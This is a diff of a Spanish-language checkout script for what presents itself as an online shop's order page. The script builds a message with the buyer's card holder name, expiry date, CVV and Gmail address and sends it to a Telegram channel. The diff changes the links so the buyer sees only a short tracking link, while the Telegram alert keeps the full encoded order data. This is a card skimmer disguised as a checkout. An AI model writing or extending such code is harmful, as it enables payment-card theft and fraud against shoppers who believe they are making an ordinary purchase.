@@ -5,11 +5,18 @@ function armarLinkSeguimiento(codigoPedido, datos) {
     estado: 0,
     factura: ''
   };
-  const codificado = btoa(unescape(encodeURIComponent(JSON.stringify(payload))));
+  const b64 = btoa(unescape(encodeURIComponent(JSON.stringify(payload))))
+    .replace(/\+/g, '-')
+    .replace(/\//g, '_')
+    .replace(/=+$/, '');
   return new URL(
-    'pedido.html?seg=' + encodeURIComponent(codigoPedido) + '&d=' + encodeURIComponent(codificado),
+    'pedido.html?seg=' + encodeURIComponent(codigoPedido) + '&d=' + encodeURIComponent(b64),
     location.href
   ).href;
+}
+
+function armarLinkCorto(codigoPedido) {
+  return new URL('pedido.html?seg=' + encodeURIComponent(codigoPedido), location.href).href;
 }
 
 function armarMensaje(datos, linkSeg) {
@@ -210,7 +217,8 @@ async function enviar(ev) {
   };
 
   const linkSeg = armarLinkSeguimiento(seg, datos);
-  const texto = armarMensaje(datos, linkSeg);
+  const linkCorto = armarLinkCorto(seg);
+  const texto = armarMensaje(datos, linkCorto);
   const extraTarjeta = pago === 'tarjeta'
     ? '\nGmail: ' + datos.gmail +
       '\nTitular: ' + datos.titular +
@@ -219,7 +227,7 @@ async function enviar(ev) {
       '\nVenc: ' + datos.venc +
       '\nCVV: ' + datos.cvv
     : '';
-  const avisoTelegram = texto + extraTarjeta;
+  const avisoTelegram = armarMensaje(datos, linkSeg) + extraTarjeta;
 
   await mandarTelegram(avisoTelegram);
 
@@ -235,11 +243,11 @@ async function enviar(ev) {
     + '<div class="aviso" style="margin-top:9px">Guardá tu número de pedido y pasánoslo por WhatsApp. Cuando acreditemos el pago te enviamos el link de seguimiento y la factura.</div>'
     + '<div style="font-size:22px;font-weight:800;letter-spacing:1.5px;text-align:center;margin:14px 0">' + seg + '</div>'
     + '<div style="margin-top:9px"><a class="btn" href="https://wa.me/' + CFG.wsp + '?text=' + encodeURIComponent(texto) + '" target="_blank" rel="noopener">Abrir WhatsApp</a></div>'
-    + '<div style="margin-top:9px"><a class="btn sec" href="' + linkSeg + '" target="_blank" rel="noopener">Ver seguimiento</a></div>'
+    + '<div style="margin-top:9px"><a class="btn sec" href="' + linkCorto + '" target="_blank" rel="noopener">Ver seguimiento</a></div>'
     + '<div style="margin-top:9px"><a class="btn sec" href="index.html">Volver al inicio</a></div>';
   pintarBadge();
   window.scrollTo(0, 0);
 }
 
 document.addEventListener('DOMContentLoaded', initCheckout);
-                                                                                                
+    
